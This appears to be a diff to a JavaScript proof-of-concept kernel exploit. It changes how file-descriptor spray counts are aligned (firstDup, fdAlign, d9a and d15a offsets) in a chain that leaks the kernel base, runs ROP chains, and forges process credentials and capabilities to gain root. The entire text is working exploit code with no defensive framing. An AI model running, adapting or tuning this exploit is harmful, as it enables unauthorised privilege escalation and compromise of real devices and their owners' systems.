@@ -37,7 +37,6 @@ const P756_PAT = 0x4141414141414141n;
 const P756_PRE_TOTAL = 4000;
 const P756_POST_TOTAL = 4220;
 const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 8220
-const P756_REFERENCE_FIRST_DUP = 14;
 // Victim mappings are 384 pages each; PAT fill is split across rounds so no
 // ROP chain exceeds the 0x7000-byte limit.
 const P756_BASE_PAGES = 256;
@@ -582,7 +581,7 @@ function poc_prepare() {
   write32(q.submitBufW + 4, 1);
   write64(q.submitBufW + 8, BigInt(q.ibRecW));
   q.gcFd = -1; q.shmFd = -1; q.shm2Fd = -1; q.xferFd = -1; q.sv0 = -1; q.sv1 = -1; q.zeroFd = -1; q.rtmFd = -1;
-  q.firstDup = -1; q.lastDup = -1; q.preEndFd = -1; q.fdAlign = 0;
+  q.firstDup = -1; q.lastDup = -1; q.preEndFd = -1;
   q.stop = false; q.leak = 'n/a'; q.leakCand = [];
   q.exploitReady = false; q.p24pg = -1; q.p24FromC2 = false; q.tbBpg = -1; q.tbOff = -1; q.tbFp = '0'; q.tbCount = 0; q.candFds = []; q.hitFd = -1; q.fakeK = 0n; q.wantFake = -1; q.kBase = 0n; q.slide = 0n; q.slideCount = 0; q.readSafe = false; q.expRead = -1;
   q.pageBOrig = null; q.pageBMod = null; q.origFp = 0n; q.origFp2 = 0n; q.fakeK2 = 0n; q.wrTarget = 0n; q.expWrite = 0; q.wrPair = false; q.fchmodRet = -1; q.wrGot = -1; q.writeOk = false; q.twentyTwo = false; q.cred = 0n; q.credLo = -1; q.credHi = -1; q.credOk = false; q.credRef = -1; q.credUid = -1; q.credRuid = -1; q.credSvuid = -1; q.credGid = -1; q.rootOk = false; q.seteuidRet = -1; q.uid1v = -1; q.euid1v = -1; q.setuidRet = -1; q.setgidRet = -1; q.uid2v = -1; q.euid2v = -1; q.gid2v = -1; q.egid2v = -1; q.credFchmodRet = -1; q.gidFchmodRet = -1; q.gid1v = -1; q.egid1v = -1; q.uidR = -1; q.euidR = -1; q.gidR = -1; q.egidR = -1; q.uidR2 = -1; q.euidR2 = -1; q.gidR2 = -1; q.egidR2 = -1; q.twentyTwo = false; q.wr32 = 0n; q.fchownRet = -1; q.fchownZeroRet = -1; q.w0 = -1; q.w1 = -1; q.wz0 = -1; q.wz1 = -1; q.wOk = false; q.wzOk = false; q.crossVal = -1; q.capsLo = -1; q.capsHi = -1; q.preCred = -1; q.cross67 = -1; q.fakeOps = 0n; q.fchmodAltRet = -1; q.capHiAfter = -1; q.fchmodUidRet = -1; q.fchmodCapRet = -1; q.seteuidBackRet = -1; q.uidC = -1; q.euidC = -1; q.capSet = false; q.twentyTwo = false; q.altUidRet = -1; q.svuid48Ret = -1; q.cap62Ret = -1; q.capHiSet = -1; q.origFlag = -1; q.origCnt = -1; q.flagPre = -1; q.cntPre = -1; q.fl0 = -1; q.fchownFlagRet = -1; q.flagPost = -1; q.cntPost = -1; q.fl1 = -1; q.restoreRet = -1; q.flag2 = -1; q.cnt2 = -1; q.fl2 = -1; q.restoredOk = false; q.newFoLow = -1; q.origFoLow = -1; q.origFoHigh = -1; q.foLow0 = -1; q.foHigh0 = -1; q.fchownChmodRet = -1; q.foLow1 = -1; q.foHigh1 = -1; q.fchmodGlobalRet = -1; q.scr0 = -1; q.chmodOk = false; q.restLo = -1; q.restHi = -1; q.newFilePtr = 0n; q.openNewRet = -1; q.closeQRet = -1; q.newFpOk = false; q.actCred = 0n; q.actLo = -1; q.actHi = -1; q.actOk = false; q.rdUid0 = -1; q.rdRuid0 = -1; q.setUidRet = -1; q.rdUid1 = -1; q.rdRuid1 = -1; q.uidA = -1; q.euidA = -1; q.restoreUidRet = -1; q.rdUid2 = -1; q.uidB = -1; q.euidB = -1; q.credEditOk = false; q.auth0 = 0n; q.auth1 = 0n; q.auth2 = 0n; q.auth3 = 0n; q.auth4 = 0n; q.caps0 = 0n; q.caps3 = 0n; q.caps4 = 0n; q.appBefore = -1; q.appAfter07 = -1; q.appRcmgr = -1; q.appRestored = -1; q.setAuth07Ret = -1; q.setAuthRcmgrRet = -1; q.setCapsRet = -1; q.restoreAuthRet = -1; q.restoreCapsRet = -1; q.credForgeOk = false; q.mntPath = 0; q.fstypePath = 0; q.fstypeKey = 0; q.fspathKey = 0; q.iov = 0; q.mp4Path = 0; q.devstatPath = 0; q.dmemcntPath = 0; q.decidPath = 0; q.mp4decidPath = 0; q.nmountRet = -1; q.dmemcntA = -1; q.mkdirRet = -1; q.mountRet = -1; q.mp4A = -1; q.mp4B = -1; q.devstatA = -1; q.devstatB = -1; q.decidC = -1; q.mp4decidC = -1; q.mountErrno = -1;
@@ -790,7 +789,7 @@ function poc_run() {
   if (R === 8) {
     if (q.stop) return [p756E()];
     const calls = [];
-    const needPre = P756_PRE_TOTAL - (1 + 150 + 240 + P756_DUP_R37 * 5) - 1 - q.fdAlign;
+    const needPre = P756_PRE_TOTAL - (1 + 150 + 240 + P756_DUP_R37 * 5) - 1;
     calls.push({ raw: p756DupRaw(t, q.zeroFd, needPre), tag: 'dPre' });
     calls.push(p756S(41, [q.zeroFd], 'dupPreEnd'));
     calls.push(p756E());
@@ -800,7 +799,9 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    // fd17 tail realign: d9a = 96 - firstDup keeps the fd table full at the 4096 page
+    // boundary when donors free. Equals 82 at firstDup=14 (unchanged), 79 at firstDup=17.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, (q.firstDup > 0 && q.firstDup < 96) ? (96 - q.firstDup) : 82), tag: 'd9a' });
     const doDrain = () => {
       const dlen = Math.min(P756_EXP.drainBytes, P756_BIG_LEN);
       calls.push(p756S(477, [P756_BIG_VA, dlen, P756_PROT_R | P756_PROT_W, P756_MAP_PRIVATE | P756_MAP_ANON | P756_MAP_FIXED, -1, 0], 'drMap'));
@@ -844,7 +845,9 @@ function poc_run() {
   if (R === 15) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
+    // fd17 tail realign: d15a = 112 - firstDup fills the table at 8192 before the readback
+    // grow. Equals 98 at firstDup=14 (unchanged), 95 at firstDup=17.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, (q.firstDup > 0 && q.firstDup < 112) ? (112 - q.firstDup) : 98), tag: 'd15a' });
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
     p756PushPm4(q, calls, q.pm4, 'cmdR3');
@@ -1520,7 +1523,7 @@ function p756ApplyTail(q, idx, tailChunks) {
 
 function p756SetupExploit(q, c1, c2, tailChunks, expectedDups) {
   const start = q.firstDup, end = q.lastDup, cnt = end - start + 1;
-  q.closeEnabled = (start > 0 && end >= start && cnt === expectedDups - q.fdAlign);
+  q.closeEnabled = (start > 0 && end >= start && cnt === expectedDups);
   q.cleanupCur = start; q.cleanupEnd = end;
   q.exploitReady = false;
   q.tailChunks = tailChunks;
@@ -1558,14 +1561,13 @@ function p756SetupExploit(q, c1, c2, tailChunks, expectedDups) {
     const scan = pair[0], region = pair[1];
     if (!strictCand.some(c => c.region === region)) continue;
     for (const bp of scan.cap16k) {
-      const sb = 8 + q.firstDup * 0x30;
-      if (q.firstDup < 0 || sb + 0x30 > P756_SZ) continue;
+      const sb = 8 + 14 * 0x30;
       const off = bp * P756_SZ + sb;
       const fp0 = p756U64(scan.b, off);
       if (fp0 > 0x1000n &&
           p756U64(scan.b, off + 8) === PAY0 &&
           p756U64(scan.b, off + 0x10) === PAY1) {
-        targets.push({ region, pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [q.firstDup], base: true });
+        targets.push({ region, pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [14], base: true });
         basePath = 1;
         break;
       }
@@ -1643,7 +1645,6 @@ function poc_done() {
     const rc = (() => { let t = 0, ok = true; let idx = 0; for (let off = 0; off < P756_PAGES * 0x1c; off += P756_SOCK_CHUNK, idx++) { const len = Math.min(P756_SOCK_CHUNK, P756_PAGES * 0x1c - off); const v = rv('cmdR2r' + idx); if (v !== len) ok = false; t += v > 0 ? v : 0; } return ok ? t : -1; })();
     const sub = rv('submitR2'), sl = rv('sleepR2');
     q.firstDup = rv('dupFirst');
-    q.fdAlign = Math.max(-8, Math.min(8, q.firstDup - P756_REFERENCE_FIRST_DUP));
     let ctl = 0, patN = 0;
     const basePatQwords = Math.min(P756_PAGES, P756_BASE_PAGES) * (P756_SZ / 8);
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === basePatQwords) ? 1 : 0; } catch (e) {}
@@ -1685,7 +1686,7 @@ function poc_done() {
     const start = q.firstDup;
     const end = q.lastDup;
     const cnt = end - start + 1;
-    q.closeEnabled = (start > 0 && end >= start && cnt === P756_TOTAL_DUPS - q.fdAlign);
+    q.closeEnabled = (start > 0 && end >= start && cnt === P756_TOTAL_DUPS);
     q.cleanupCur = start; q.cleanupEnd = end;
     const err = p756ReadErrno(v, q);
     const mpc2 = -3, mpg2 = -3, tr2 = -3;
